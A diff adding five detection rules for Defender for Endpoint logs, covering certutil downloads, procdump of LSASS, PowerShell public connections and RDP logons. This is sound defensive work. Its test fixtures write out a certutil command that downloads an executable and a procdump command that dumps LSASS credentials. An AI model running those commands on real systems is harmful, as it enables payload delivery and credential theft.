@@ -1,0 +1,96 @@
+title: certutil used to download a file
+id: mde-certutil-download
+status: stable
+description: certutil.exe was run with -urlcache or -verifyctl and a URL, a built-in way to download a payload.
+author: Logforge
+tags: [attack.command_and_control, attack.t1105]
+logsource: {product: windows, service: mde}
+detection:
+  selection:
+    service: mde
+    process_name: certutil.exe
+    command_line|contains: [-urlcache, -verifyctl]
+  url:
+    command_line|contains: ["http://", "https://"]
+  condition: selection and url
+fixtures:
+  true_positive: {service: mde, process_name: certutil.exe, command_line: "certutil.exe -urlcache -split -f http://198.51.100.77/a.exe a.exe"}
+  true_negative: {service: mde, process_name: certutil.exe, command_line: "certutil.exe -hashfile setup.msi SHA256"}
+level: high
+---
+title: LSASS dumped with procdump
+id: mde-procdump-lsass
+status: stable
+description: Sysinternals procdump was pointed at lsass.exe to write its memory, and the credentials in it, to a file.
+author: Logforge
+tags: [attack.credential_access, attack.t1003.001]
+logsource: {product: windows, service: mde}
+detection:
+  selection:
+    service: mde
+    process_name: [procdump.exe, procdump64.exe]
+    command_line|contains: lsass
+  condition: selection
+fixtures:
+  true_positive: {service: mde, process_name: procdump64.exe, command_line: "procdump64.exe -accepteula -ma lsass.exe l.dmp"}
+  true_negative: {service: mde, process_name: procdump64.exe, command_line: "procdump64.exe -ma w3wp.exe w.dmp"}
+level: critical
+---
+title: Defender for Endpoint high severity alert
+id: mde-high-severity-alert
+status: stable
+description: Defender for Endpoint raised a high severity alert.
+author: Logforge
+tags: [attack.execution, attack.t1204]
+logsource: {product: windows, service: mde}
+detection:
+  selection:
+    service: mde
+    table: AlertInfo
+    severity_label: high
+  condition: selection
+fixtures:
+  true_positive: {service: mde, table: AlertInfo, severity_label: high}
+  true_negative: {service: mde, table: AlertInfo, severity_label: informational}
+level: high
+---
+title: PowerShell connects to a public address
+id: mde-powershell-public-connection
+status: stable
+description: powershell.exe opened a connection to an address outside the private ranges, often a download cradle or a command-and-control channel.
+author: Logforge
+tags: [attack.command_and_control, attack.t1071.001]
+logsource: {product: windows, service: mde}
+detection:
+  selection:
+    service: mde
+    table: DeviceNetworkEvents
+    process_name: [powershell.exe, pwsh.exe]
+  private:
+    dst_ip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8]
+  condition: selection and not private
+fixtures:
+  true_positive: {service: mde, table: DeviceNetworkEvents, process_name: powershell.exe, dst_ip: 198.51.100.77}
+  true_negative: {service: mde, table: DeviceNetworkEvents, process_name: powershell.exe, dst_ip: 10.0.0.10}
+level: medium
+---
+title: Remote desktop logon from a public address
+id: mde-rdp-logon-public
+status: stable
+description: A RemoteInteractive (RDP) logon succeeded from an address outside the private ranges.
+author: Logforge
+tags: [attack.lateral_movement, attack.t1021.001]
+logsource: {product: windows, service: mde}
+detection:
+  selection:
+    service: mde
+    table: DeviceLogonEvents
+    outcome: SUCCESS
+    logon_type: RemoteInteractive
+  private:
+    src_ip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16]
+  condition: selection and not private
+fixtures:
+  true_positive: {service: mde, table: DeviceLogonEvents, outcome: SUCCESS, logon_type: RemoteInteractive, src_ip: 203.0.113.50}
+  true_negative: {service: mde, table: DeviceLogonEvents, outcome: SUCCESS, logon_type: RemoteInteractive, src_ip: 192.168.1.20}
+level: medium
